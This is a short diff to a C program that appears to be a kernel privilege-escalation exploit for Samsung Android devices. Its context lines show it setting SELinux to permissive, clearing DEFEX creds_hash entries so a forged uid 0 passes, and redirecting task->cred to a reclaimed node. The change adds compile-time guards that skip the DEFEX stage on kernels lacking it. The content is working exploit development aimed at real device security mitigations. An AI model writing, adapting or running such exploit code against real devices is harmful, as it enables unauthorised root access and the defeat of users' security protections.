@@ -3980,6 +3980,7 @@ int main(int argc, char **argv)
         if (stage_write(0, 0, "selinux", raw, NULL, SELINUX_ENFORCE_ZAP))
             park_forever("selinux write failed");
         logf("[+] selinux permissive\n");
+#if HAVE_CREDS_FAST_HASH
         {
             struct plant_res r;
 
@@ -3989,6 +3990,9 @@ int main(int argc, char **argv)
                 park_forever("defex hash clear failed");
         }
         logf("[+] DEFEX enforce gate set\n");
+#else
+        logf("[+] no DEFEX creds_hash on this kernel; skipping gate\n");
+#endif
         /*
          * The pool worklist address is wq->dfl_pwq->pool->worklist, which
          * needs a read primitive we do not have.  Stub: this stage parks
@@ -4020,11 +4024,15 @@ int main(int argc, char **argv)
          * the stored uid against the forged one; a zero entry matches uid 0
          * and the check passes ("mov w0, wzr; ret" path).
          */
+#if HAVE_CREDS_FAST_HASH
         if (stage_write(0, 0, "defex_hash", raw, NULL,
                         CREDS_FAST_HASH_STATIC +
                             (unsigned long long)C * 8))
             park_forever("defex hash clear failed");
         logf("[+] DEFEX creds_hash[%d] cleared\n", C);
+#else
+        logf("[+] no DEFEX creds_hash on this kernel; skipping gate\n");
+#endif
         /*
          * Point task->cred at the reclaimed node.  parent_color == node
          * makes rb_erase write the node address into task->cred; the
